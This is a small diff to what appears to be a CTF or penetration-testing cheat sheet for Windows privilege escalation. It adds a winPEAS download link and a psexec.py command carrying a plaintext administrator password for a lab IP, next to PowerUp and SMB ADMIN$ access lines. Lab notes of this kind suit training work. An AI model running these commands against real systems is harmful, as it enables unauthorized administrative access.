@@ -87,6 +87,7 @@ whoami /groups
 Import-Module .\PowerUp.ps1; Invoke-AllChecks
 
 # WinPEAS (PEAS family)
+https://github.com/carlospolop/PEASS-ng/releases/download/refs%2Fpull%2F260%2Fmerge/winPEASx64.exe
 .\winPEAS.bat
 
 # Seatbelt
@@ -217,4 +218,9 @@ smbclient /10.129.45.78/ADMIN$ -U Administrator
 > dir 
 > get
 
+```
+
+## Connect
+```
+psexec.py 'administrator:MEGACORP_4dm1n!!@10.129.33.193'
 ```
